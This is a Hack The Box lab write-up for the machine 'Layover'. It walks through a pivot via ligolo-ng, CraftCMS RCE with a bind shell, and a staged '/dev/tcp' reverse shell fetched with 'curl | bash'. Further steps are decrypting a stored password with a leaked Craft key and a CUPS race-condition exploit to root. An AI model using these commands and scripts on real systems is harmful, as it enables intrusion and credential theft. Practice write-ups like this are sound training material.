@@ -1,0 +1,582 @@
+---
+title: Layover HTB writeup
+description: Writeup for the HTB machine Layover
+pubDate: 2026-09-30
+machine: Layover
+tags: [HTB,Machine]
+---
+
+**OS:** Linux
+**IP(s):** 10.13.37.182 (airside-ws01, wireless pivot host) → 10.13.37.10 (portal.international.htb, CraftCMS target)
+
+## Attack Chain
+
+### Recon
+
+I performed a full TCP port scan against the box to look for open ports and services.
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Layover]
+└─$ sudo nmap -Pn -n -sC -sV -v -p- -oA tcp_port_scan 10.13.37.182
+
+< ... SNIP ... >
+Nmap scan report for 10.13.37.182
+Host is up (0.025s latency).
+
+PORT     STATE  SERVICE       VERSION
+22/tcp   open   ssh           OpenSSH 9.6p1 Ubuntu 3ubuntu13.18 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 e5:3f:74:92:2a:ce:94:22:d9:88:37:1e:24:bd:82:a3 (ECDSA)
+|_  256 68:27:a3:a7:60:3e:a2:07:6c:dc:03:48:bb:23:7a:94 (ED25519)
+
+3389/tcp open   ms-wbt-server Microsoft Terminal Service
+Service Info: OSs: Linux, Windows; CPE: cpe:/o:linux:linux_kernel, cpe:/o:microsoft:windows
+
+Read data files from: /usr/share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Sun Sep 27 21:19:59 2026 -- 1 IP address (1 host up) scanned in 17.11 seconds
+```
+
+Only SSH and an RDP service were exposed on the host I could reach directly, which told me this box wasn't going to be a straightforward "exploit the one open web port" scenario. With provided credentials in hand, I connected over RDP with `xfreerdp3` to see what kind of environment I'd landed in.
+
+```sh
+xfreerdp3 /v:10.129.38.150 /u:contractor /p:'Contractor2026!'
+```
+
+The RDP session dropped me onto what turned out to be a wireless workstation (`airside-ws01`) rather than the actual scored target. This was clearly meant to be a pivot point into an internal network I couldn't see yet.
+
+To get tooling access into that internal network, I set up a [ligolo-ng](https://github.com/nicocha30/ligolo-ng) proxy server on my attacker box:
+
+```sh
+sudo ligolo-proxy -selfcert
+```
+
+...then uploaded the `ligolo_agent` binary to `airside-ws01` over the RDP session and ran it from there to connect to my listener server:
+
+```sh
+./ligolo_agent -connect <Attacker IP>:11601 --ignore-cert
+```
+
+The agent connected successfully, giving me an interactive session on the pivot host:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Layover]
+└─$ sudo ligolo-proxy -selfcert
+
+ligolo-ng » INFO[0019] Agent joined.                                 id=020000000200 name=root@airside-ws01 remote="10.129.38.150:46240"
+ligolo-ng » session
+? Specify a session : 1 - root@airside-ws01 - 10.129.38.150:46240 - 020000000200
+[Agent : root@airside-ws01] » ifconfig
+┌────────────────────────────────────┐
+│ Interface 0                        │
+├──────────────┬─────────────────────┤
+│ Name         │ lo                  │
+│ Hardware MAC │                     │
+│ MTU          │ 65536               │
+│ Flags        │ up|loopback|running │
+│ IPv4 Address │ 127.0.0.1/8         │
+│ IPv6 Address │ ::1/128             │
+└──────────────┴─────────────────────┘
+┌───────────────────────────────────────────────┐
+│ Interface 1                                   │
+├──────────────┬────────────────────────────────┤
+│ Name         │ wlan2                          │
+│ Hardware MAC │ 02:00:00:00:02:00              │
+│ MTU          │ 1500                           │
+│ Flags        │ up|broadcast|multicast|running │
+│ IPv4 Address │ 10.13.37.182/24                │
+│ IPv6 Address │ fe80::6a20:e78f:d01f:5e9/64    │
+└──────────────┴────────────────────────────────┘
+┌───────────────────────────────────────────────┐
+│ Interface 2                                   │
+├──────────────┬────────────────────────────────┤
+│ Name         │ wlan3                          │
+│ Hardware MAC │ 02:00:00:00:03:00              │
+│ MTU          │ 1500                           │
+│ Flags        │ up|broadcast|multicast|running │
+│ IPv4 Address │ 10.13.37.131/24                │
+│ IPv6 Address │ fe80::acc8:3529:b280:bdeb/64   │
+└──────────────┴────────────────────────────────┘
+┌───────────────────────────────────────────────────────────┐
+│ Interface 3                                              │
+├──────────────┬───────────────────────────────────────────┤
+│ Name         │ eth0                                      │
+│ Hardware MAC │ 00:16:3e:83:ea:41                         │
+│ MTU          │ 1500                                      │
+│ Flags        │ up|broadcast|multicast|running            │
+│ IPv4 Address │ 10.159.143.45/24                          │
+│ IPv6 Address │ fd42:3ff5:6554:20e5:216:3eff:fe83:ea41/64 │
+└──────────────┴───────────────────────────────────────────┘
+```
+
+`airside-ws01` was multihomed - a loopback, a `wlan2` interface on the same `10.13.37.0/24` subnet I'd scanned from, a second wireless interface `wlan3` on a different `/24`, and an `eth0` on an internal `10.159.143.0/24`. That second wireless interface immediately stood out as worth investigating further, so before doing anything else I added both wireless subnets as autoroutes through the ligolo tunnel:
+
+```sh
+[Agent : root@airside-ws01] » autoroute
+? Select routes to add: 10.13.37.182/24, 10.13.37.131/24
+? Create a new interface or use an existing one? Create a new interface
+? Enter interface name (leave empty for random name): plswork
+INFO[0101] Using custom interface name: plswork
+INFO[0101] Interface plswork configured (will be created on tunnel start)
+INFO[0101] Creating routes for plswork...
+? Start the tunnel? Yes
+INFO[0102] Starting tunnel to root@airside-ws01 (020000000200)
+```
+
+With the tunnel live, I dug into the wireless setup on the pivot host itself. `wlan2` was associated with an access point advertising as `"HTB International WiFi"`, while `wlan3` was free to be flipped into monitor mode for passive capture:
+
+```sh
+
+contractor@airside-ws01:~/Desktop$ sudo nmcli device set wlan3 managed no
+contractor@airside-ws01:~/Desktop$ sudo iw dev wlan3 set channel 6
+contractor@airside-ws01:~/Desktop$ iwconfig
+lo        no wireless extensions.
+
+wlan2     IEEE 802.11  ESSID:"HTB International WiFi"
+          Mode:Managed  Frequency:2.437 GHz  Access Point: 02:00:00:00:00:00
+          Bit Rate:54 Mb/s   Tx-Power=20 dBm
+          Retry short limit:7   RTS thr:off   Fragment thr:off
+          Power Management:on
+          Link Quality=70/70  Signal level=-30 dBm
+          Rx invalid nwid:0  Rx invalid crypt:0  Rx invalid frag:0
+          Tx excessive retries:0  Invalid misc:22   Missed beacon:0
+
+wlan3     IEEE 802.11  Mode:Monitor  Frequency:2.437 GHz  Tx-Power=20 dBm
+          Retry short limit:7   RTS thr:off   Fragment thr:off
+          Power Management:on
+
+eth0      no wireless extensions.
+
+contractor@airside-ws01:~/Desktop$ ip a
+1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+    inet 127.0.0.1/8 scope host lo
+       valid_lft forever preferred_lft forever
+    inet6 ::1/128 scope host
+       valid_lft forever preferred_lft forever
+6: wlan2: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP group default qlen 1000
+    link/ether 02:00:00:00:02:00 brd ff:ff:ff:ff:ff:ff
+    inet 10.13.37.182/24 brd 10.13.37.255 scope global dynamic noprefixroute wlan2
+       valid_lft 42988sec preferred_lft 42988sec
+    inet6 fe80::6a20:e78f:d01f:5e9/64 scope link noprefixroute
+       valid_lft forever preferred_lft forever
+7: wlan3: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP group default qlen 1000
+    link/ieee802.11/radiotap 02:00:00:00:03:00 brd ff:ff:ff:ff:ff:ff
+    inet 10.13.37.131/24 brd 10.13.37.255 scope global dynamic noprefixroute wlan3
+       valid_lft 43115sec preferred_lft 43115sec
+10: eth0@if11: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP group default qlen 1000
+    link/ether 00:16:3e:83:ea:41 brd ff:ff:ff:ff:ff:ff link-netnsid 0
+    inet 10.159.143.45/24 metric 100 brd 10.159.143.255 scope global dynamic eth0
+       valid_lft 3396sec preferred_lft 3396sec
+    inet6 fd42:3ff5:6554:20e5:216:3eff:fe83:ea41/64 scope global mngtmpaddr noprefixroute
+       valid_lft forever preferred_lft forever
+    inet6 fe80::216:3eff:fe83:ea41/64 scope link
+       valid_lft forever preferred_lft forever
+```
+
+Locking `wlan3` to channel 6 mattered. that's the channel the `"HTB International WiFi"` AP that `wlan2` was associated to was actually broadcasting on, and without pinning it the monitor-mode capture was mostly broadcast noise and malformed packets rather than anything relevant.
+
+!(Test)(C:\\Users\\HP\\Documents\\CPTS_notes\\Pasted image 20260927210621.png)
+
+### Foothold
+
+With the network topology mapped out, further port scanning through the pivot turned up an HTTP server on `10.13.37.10` that hadn't been visible from my original vantage point. Browsing to it and poking around the page structure, it seems to be a **CraftCMS** web application instance.
+
+Searching for known CraftCMS vulnerabilities online resulted in finding a public proof-of-concept for a blind authenticated RCE: [CVE-2026-28695-craft-rce-bypass](https://github.com/gbuyssens/CVE-2026-28695-craft-rce-bypass). I pulled the PoC down to my attacker host and ran it against the target with credentials I already had, using its bind-shell option to plant a listener on the target itself:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Layover]
+└─$ python3 poc.py -u 'jenny' -p 'Fl1ghtDeck2026!' http://10.13.37.10 --bind
+
+
+[+] authenticated as jenny
+[*] planting bind shell: setsid socat TCP-LISTEN:4445,reuseaddr,fork EXEC:/bin/sh
+whoami
+[*] fired (HTTP None, t+8.01s) — setsid keeps the listener alive
+[+] connect:  nc 10.13.37.10 4445
+```
+
+Connecting to the freshly planted bind shell confirmed command execution as `www-data`:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Layover]
+└─$ nc 10.13.37.10 4445
+whoami
+www-data
+ls
+assets
+cpresources
+dining.html
+flights.html
+index.html
+index.php
+miles
+terminal.html
+```
+
+A raw netcat bind shell isn't the most stable thing to work from, so once execution was confirmed I upgraded to a proper reverse shell. First I told ligolo-ng to forward inbound connections on the pivot host back to my attacker box, for both an HTTP staging server and a reverse-shell listener:
+
+```sh
+[Agent : root@airside-ws01] » listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80
+INFO[1515] Listener 0 created on remote agent!
+[Agent : root@airside-ws01] » listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444
+INFO[1935] Listener 1 created on remote agent!
+```
+
+Then I staged a small reverse-shell payload behind a local HTTP server:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Layover]
+└─$ cat payload.sh
+#!/bin/bash
+
+/bin/bash -c "bash -i >& /dev/tcp/10.13.37.131/4444 0>&1
+
+┌──(bruh㉿bruh)-[~/Desktop/htb/Layover]
+└─$ python3 -m http.server 80
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+```
+
+...and started a listener for the callback (I used `penelope`):
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Layover]
+└─$ penelope -p 4444
+[+] Listening for reverse shells ...
+```
+
+With everything staged, I used the original bind shell one more time to pull and execute the payload:
+
+```sh
+curl http://10.13.37.131/payload.sh | bash
+```
+
+The listener caught the callback and I had a stable interactive shell as `www-data` on the actual target:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Layover]
+└─$ penelope -p 4444
+
+[+] Got reverse shell from portal~127.0.0.1-Linux-x86_64 😍 Assigned SessionID <2>
+
+< ... SNIP ... >
+
+www-data@portal:/tmp$
+www-data@portal:/tmp$ id
+id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+www-data@portal:/tmp$ whoami
+whoami
+```
+
+### Lateral Escalation
+
+Basic enumeration from `www-data` didn't turn up much on its own — there was only a single local user, `aporter`, aside from root:
+
+```sh
+www-data@portal:/$ cat /etc/passwd | grep bash
+root:x:0:0:root:/root:/bin/bash
+aporter:x:1001:1001::/home/aporter:/bin/bash
+```
+
+So the next logical move was to go through the CraftCMS install itself for anything sensitive. Navigating to `/var/www/html/portal`, a `.env` file belonging to the application immediately stood out:
+
+```sh
+www-data@portal:~/portal$ ls -la
+ls -la
+
+total 372
+drwxr-xr-x  8   197108   197121   4096 Sep  9 16:17 .
+drwxr-xr-x  4   197108   197121   4096 Sep 23 13:14 ..
+-rw-r--r--  1 www-data www-data    753 Aug 10 18:37 .env
+-rw-r--r--  1 www-data www-data    411 May 13 23:11 .env.example.dev
+-rw-r--r--  1 www-data www-data    623 May 13 23:11 .env.example.production
+-rw-r--r--  1 www-data www-data    619 May 13 23:11 .env.example.staging
+-rw-r--r--  1 www-data www-data     31 May 13 23:11 .gitignore
+-rw-r--r--  1 www-data www-data    553 May 13 23:11 bootstrap.php
+-rw-r--r--  1 www-data www-data    630 Aug 11 13:29 composer.json
+-rw-r--r--  1 www-data www-data 314414 Jul 15 21:17 composer.lock
+drwxr-xr-x  4 www-data www-data   4096 Aug 11 13:29 config
+-rwxr-xr-x  1 www-data www-data    309 May 13 23:11 craft
+drwxr-xr-x  3 www-data www-data   4096 Aug 11 13:29 modules
+drwxr-xr-x  6 www-data www-data   4096 Sep 27 13:24 storage
+drwxr-xr-x  2 www-data www-data   4096 May 13 23:11 templates
+drwxr-xr-x 54 www-data www-data   4096 Jul 15 21:18 vendor
+drwxr-xr-x  5   197108   197121   4096 Aug 12 17:12 web
+```
+
+Reading it out gave me both database credentials and Craft's application security key — both very useful for what came next:
+
+```sh
+www-data@portal:~/portal$ cat .env
+cat .env
+# Read about configuration, here:
+# https://craftcms.com/docs/5.x/configure.html
+
+# The application ID used to to uniquely store session and cache data, mutex locks, and more
+CRAFT_APP_ID=CraftCMS--41606de1-cf7a-4fc5-8b1e-6f746d801adf
+
+# The environment Craft is currently running in (dev, staging, production, etc.)
+CRAFT_ENVIRONMENT=production
+
+# General settings
+CRAFT_SECURITY_KEY=IGckihiFK64_lrSgJJ6QLkiPz-ow13Lr
+CRAFT_DEV_MODE=false
+CRAFT_ALLOW_ADMIN_CHANGES=false
+CRAFT_DISALLOW_ROBOTS=true
+
+CRAFT_DB_DRIVER=mysql
+CRAFT_DB_SERVER=127.0.0.1
+CRAFT_DB_PORT=3306
+CRAFT_DB_DATABASE=craft
+CRAFT_DB_USER=craftuser
+CRAFT_DB_PASSWORD=CraftDB_pw_2026
+CRAFT_DB_TABLE_PREFIX=
+
+PRIMARY_SITE_URL=http://portal.international.htb/
+CRAFT_ENABLE_TWIG_SANDBOX=true
+```
+
+#### Enumerating MySQL
+
+With database credentials in hand, I logged into the local MySQL instance to see what the `craft` database contained:
+
+```sh
+www-data@portal:~/portal$ mysql -u craftuser -p'CraftDB_pw_2026'
+
+< ... SNIP ... >
+
+MariaDB [(none)]> show databases;
++--------------------+
+| Database           |
++--------------------+
+| craft              |
+| information_schema |
++--------------------+
+```
+
+Digging through the `craft` schema, two tables stood out: the standard `users` table, and a non-standard custom table, `htbairways_settings`.
+
+```sh
+MariaDB [craft]> select * from users;
++----+---------+------------------+--------+---------+--------+-----------+-------+----------+----------------+-----------+----------+--------------------------------------+--------------------------------------------------------------+---------------------+--------------------+-------------------------+-------------------+----------------------+-------------+--------------+------------------+----------------------------+-----------------+-----------------------+------------------------+---------------------+---------------------+
+| id | photoId | affiliatedSiteId | active | pending | locked | suspended | admin | username | fullName       | firstName | lastName | email                                 | password                                                      | lastLoginDate       | lastLoginAttemptIp | invalidLoginWindowStart | invalidLoginCount | lastInvalidLoginDate | lockoutDate | hasDashboard | verificationCode | verificationCodeIssuedDate | unverifiedEmail | passwordResetRequired | lastPasswordChangeDate | dateCreated         | dateUpdated         |
++----+---------+------------------+--------+---------+--------+-----------+-------+----------+----------------+-----------+----------+--------------------------------------+--------------------------------------------------------------+---------------------+--------------------+-------------------------+-------------------+----------------------+-------------+--------------+------------------+----------------------------+-----------------+-----------------------+------------------------+---------------------+---------------------+
+|  1 |    NULL |             NULL |      1 |       0 |      0 |         0 |     1 | admin    | NULL           | NULL      | NULL     | admin@htb-international.htb           | $2y$13$ZdTZwteklJx2.z6sEY35pehuiOsB28y3sGJTNozu.xTpYRe4MCGg2  | 2026-07-16 10:10:55 | NULL               | NULL                    |              NULL | NULL                 | NULL        |            0 | NULL             | NULL                       | NULL            |                     0 | 2026-07-15 21:21:19    | 2026-07-15 21:21:19 | 2026-07-16 10:10:55 |
+|  2 |    NULL |             NULL |      1 |       0 |      0 |         0 |     0 | jenny    | Jenny Crawford | Jenny     | Crawford | jenny.crawford@htb-international.htb  | $2y$13$abHJk/QQLb8BE4L2pkBblebjEeWCMyFAdwguN2d7rDHZnnHJWvG7q  | 2026-09-27 13:37:57 | NULL               | NULL                    |              NULL | NULL                 | NULL        |            1 | NULL             | NULL                       | NULL            |                     0 | 2026-07-16 10:13:34    | 2026-07-16 10:13:34 | 2026-09-27 13:37:57 |
++----+---------+------------------+--------+---------+--------+-----------+-------+----------+----------------+-----------+----------+--------------------------------------+--------------------------------------------------------------+---------------------+--------------------+-------------------------+-------------------+----------------------+-------------+--------------+------------------+----------------------------+-----------------+-----------------------+------------------------+---------------------+---------------------+
+```
+
+```sh
+MariaDB [craft]> SELECT * FROM htbairways_settings;
++----+-------------------+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------+---------------------+---------------------+
+| id | name              | value                                                                                                                                                                          | dateCreated         | dateUpdated         |
++----+-------------------+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------+---------------------+---------------------+
+|  1 | mailRelayPassword | u0E7OgbBeWhhPn1HajsFMDg0ZDJhNzUwZTUyNGMxYjBlZDk0MGFkZWE5MmEyMzc0ZjhmMmM4OGNiNTRiNDAzZTA2YWFjM2U5OWU2YWIzMGUPrGNmIwqUOPL3Y0gahxRF5wvwsBHdA3Pf4+d1XnQ4I3W/cqDF7Pr/58qVfPoNl5w= | 2026-07-16 03:19:52 | 2026-07-16 03:19:52 |
+|  2 | mailRelayHost     | mail.htbairways.htb                                                                                                                                                            | 2026-08-11 13:31:23 | 2026-08-11 13:31:23 |
+|  3 | mailRelayPort     | 587                                                                                                                                                                             | 2026-08-11 13:31:23 | 2026-08-11 13:31:23 |
+|  4 | mailRelayUser     | aporter                                                                                                                                                                         | 2026-08-11 13:31:23 | 2026-08-11 13:31:23 |
++----+-------------------+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------+---------------------+---------------------+
+```
+
+I already had a plaintext password for `jenny`, but cracking the `admin` bcrypt hash offline didn't pan out. The `mailRelayPassword` blob was more promising: the `mailRelayUser` value pointed at `aporter` — the one local user I'd already spotted in `/etc/passwd` — and Craft's own application security key can be used to decrypt values it encrypted itself. Craft (built on Yii2) encrypts values using an HKDF-SHA256 derived key plus an HMAC-SHA256 authentication tag, so I wrote a small script to reproduce that scheme against the blob:
+
+```python
+import base64, hmac, hashlib
+from Crypto.Cipher import AES
+
+BLOB_B64 = "u0E7OgbBeWhhPn1HajsFMDg0ZDJhNzUwZTUyNGMxYjBlZDk0MGFkZWE5MmEyMzc0ZjhmMmM4OGNiNTRiNDAzZTA2YWFjM2U5OWU2YWIzMGUPrGNmIwqUOPL3Y0gahxRF5wvwsBHdA3Pf4+d1XnQ4I3W/cqDF7Pr/58qVfPoNl5w="
+SECURITY_KEY = "IGckihiFK64_lrSgJJ6QLkiPz-ow13Lr"
+
+blob = base64.b64decode(BLOB_B64)
+print(f"Total decoded length: {len(blob)} bytes")
+
+AUTH_KEY_INFO = b"AuthorizationKey"
+
+def hkdf(secret: bytes, salt: bytes, info: bytes, length: int) -> bytes:
+    if salt is None or len(salt) == 0:
+        salt = b"\x00" * hashlib.sha256().digest_size
+    prk = hmac.new(salt, secret, hashlib.sha256).digest()
+    okm = b""
+    t = b""
+    i = 1
+    while len(okm) < length:
+        t = hmac.new(prk, t + info + bytes([i]), hashlib.sha256).digest()
+        okm += t
+        i += 1
+    return okm[:length]
+
+def unpad_pkcs7(data: bytes) -> bytes:
+    pad_len = data[-1]
+    if pad_len < 1 or pad_len > 16:
+        raise ValueError("bad padding")
+    return data[:-pad_len]
+
+def try_decrypt(key_size: int, rawhash: bool, label: str):
+    try:
+        key_salt = blob[:key_size]
+        rest = blob[key_size:]
+
+        secret = SECURITY_KEY.encode()
+        key = hkdf(secret, key_salt, b"", key_size)  # info=None -> empty
+        auth_key = hkdf(key, None, AUTH_KEY_INFO, key_size)
+
+        if rawhash:
+            mac_len = 32
+            mac = rest[:mac_len]
+            pure_data = rest[mac_len:]
+            calc_mac = hmac.new(auth_key, pure_data, hashlib.sha256).digest()
+        else:
+            mac_len = 64
+            mac = rest[:mac_len]
+            pure_data = rest[mac_len:]
+            calc_mac = hmac.new(auth_key, pure_data, hashlib.sha256).hexdigest().encode()
+
+        valid = hmac.compare_digest(mac, calc_mac)
+        print(f"[{label}] keySize={key_size} MAC valid: {valid}")
+        if not valid:
+            return None
+
+        iv = pure_data[:16]
+        ciphertext = pure_data[16:]
+        cipher = AES.new(key, AES.MODE_CBC, iv)
+        pt = cipher.decrypt(ciphertext)
+        pt = unpad_pkcs7(pt)
+        print(f"[{label}] DECRYPTED: {pt!r}")
+        return pt
+    except Exception as e:
+        print(f"[{label}] keySize={key_size} failed: {e}")
+        return None
+
+for key_size in (16, 32):
+    for rawhash in (False, True):
+        label = f"AES-{key_size*8}-CBC rawhash={rawhash}"
+        try_decrypt(key_size, rawhash, label)
+```
+
+Running it against the blob recovered the plaintext password: `Skyp0rt_Relay!26`. That, paired with the `aporter` username already implied by `mailRelayUser`, was enough to switch users successfully:
+
+```sh
+www-data@portal:~/portal$ su - aporter
+Password:
+
+aporter@portal:~$ id
+uid=1001(aporter) gid=1001(aporter) groups=1001(aporter)
+aporter@portal:~$ whoami
+aporter
+```
+
+From there, grabbing the user flag was just a matter of navigating to the home directory:
+
+```sh
+aporter@portal:~$ cd /home
+
+aporter@portal:/home$ ls
+aporter
+
+aporter@portal:/home$ cd aporter/
+aporter@portal:~$ ls -la
+total 28
+drwxr-x--- 3 aporter aporter 4096 Sep 23 13:14 .
+drwxr-xr-x 3 root    root    4096 Sep 23 13:14 ..
+-rw-r--r-- 1 root    root       0 Sep 24 12:43 .bash_history
+-rw-r--r-- 1 aporter aporter  220 Mar 31  2024 .bash_logout
+-rw-r--r-- 1 aporter aporter 3771 Mar 31  2024 .bashrc
+drwx------ 2 aporter aporter 4096 Sep 23 13:14 .cache
+-rw-r--r-- 1 aporter aporter  807 Mar 31  2024 .profile
+-rw-r----- 1 aporter aporter   33 Sep 27 12:03 user.txt
+
+aporter@portal:~$ cat user.txt
+```
+
+```
+user.txt: <redacted>
+```
+
+### Privilege Escalation
+
+With a foothold as `aporter`, the next step was finding a way up to root. A look at listening services turned up an interesting local-only port, `631` — CUPS, handling print job submission, status monitoring, and its own web admin interface.
+
+```sh
+www-data@portal:~/portal$ ss -tuln
+ss -tuln
+Netid State  Recv-Q Send-Q Local Address:Port Peer Address:PortProcess
+udp   UNCONN 0      0         127.0.0.54:53        0.0.0.0:*
+udp   UNCONN 0      0      127.0.0.53%lo:53        0.0.0.0:*
+tcp   LISTEN 0      4096   127.0.0.53%lo:53        0.0.0.0:*
+tcp   LISTEN 0      80         127.0.0.1:3306      0.0.0.0:*
+tcp   LISTEN 0      4096       127.0.0.1:631       0.0.0.0:*
+tcp   LISTEN 0      4096         0.0.0.0:22        0.0.0.0:*
+tcp   LISTEN 0      4096      127.0.0.54:53        0.0.0.0:*
+tcp   LISTEN 0      511          0.0.0.0:80        0.0.0.0:*
+tcp   LISTEN 0      4096           [::1]:631          [::]:*
+tcp   LISTEN 0      5                  *:4445            *:*
+tcp   LISTEN 0      4096            [::]:22           [::]:*
+tcp   LISTEN 0      511             [::]:80           [::]:*
+```
+
+Fingerprinting the CUPS version and searching for known issues turned up a race-condition privilege escalation with a public PoC: [CVE-2026-34990-poc](https://github.com/0xc4rc3l/CVE-2026-34990-poc/). I copied the exploit script over to the target and ran it directly. It won the race, wrote an entry into `/etc/sudoers.d/`, and dropped me straight into a root shell:
+
+```sh
+aporter@portal:/tmp$ python3 poc_cups.py
+[*] CUPS 2.4.16 Local-printer exploit
+[*] Target file: /etc/sudoers.d/aporter-pwn
+[*] Starting Local-token capture...
+[+] Captured token: C3C95A8A1B0F0BEB7C4EDA7401BEDFE8
+[+] Local token obtained
+[*] Candidate attempt 1/12
+[+] Target path is inaccessible to aporter; testing sudo...
+[+] Target file appears to have been created!
+[*] Testing sudo...
+uid=0(root) gid=0(root) groups=0(root)
+
+
+
+[+] SUCCESS
+[+] Root shell:
+root@portal:/home/aporter# id
+uid=0(root) gid=0(root) groups=0(root)
+
+root@portal:/tmp# whoami
+root
+```
+
+### Root
+
+With a root shell in hand, the last step was grabbing the flag from `/root`.
+
+```sh
+root@portal:/home/aporter# cd /root
+root@portal:~# ls -la
+total 36
+drwx------  6 root   root   4096 Sep 23 13:14 .
+drwxr-xr-x 21 197108 197121 4096 Sep 23 13:14 ..
+-rw-r--r--  1 root   root      0 Sep 24 12:43 .bash_history
+-rw-r--r--  1 root   root   3106 Apr 22  2024 .bashrc
+drwxr-xr-x  3 root   root   4096 Sep 23 13:14 .cache
+drwxr-xr-x  3 root   root   4096 Sep 23 13:14 .config
+drwxr-xr-x  3 root   root   4096 Sep 23 13:14 .local
+-rw-r--r--  1 root   root    161 Apr 22  2024 .profile
+drwx------  2 root   root   4096 Sep 23 13:14 .ssh
+-rw-------  1 root   root     33 Sep 27 12:03 root.txt
+root@portal:~# cat root.txt
+```
+
+```
+root.txt: <redacted>
+```
+
+## Summary
+
+| Item | Value |
+|------|-------|
+| Initial access | RDP into pivot host `airside-ws01`, ligolo-ng tunnel + autoroute to internal `10.13.37.0/24` |
+| Initial foothold | Authenticated blind RCE in CraftCMS (CVE-2026-28695) → `www-data` shell on `portal.international.htb` |
+| User privesc | Decrypted a Craft-encrypted `mailRelayPassword` blob from the DB using the leaked `CRAFT_SECURITY_KEY`, recovering `aporter`'s password |
+| Root privesc | CUPS local race-condition privilege escalation (CVE-2026-34990) writing a sudoers rule |
+| Key CVEs | CVE-2026-28695 (CraftCMS auth RCE), CVE-2026-34990 (CUPS race condition) |
+
+## References
+
+- https://github.com/gbuyssens/CVE-2026-28695-craft-rce-bypass/blob/main/exploit.py
+- https://github.com/0xc4rc3l/CVE-2026-34990-poc/blob/main/exploit.py
+- https://github.com/OpenPrinting/cups/security/advisories/GHSA-c54j-2vqw-wpwp
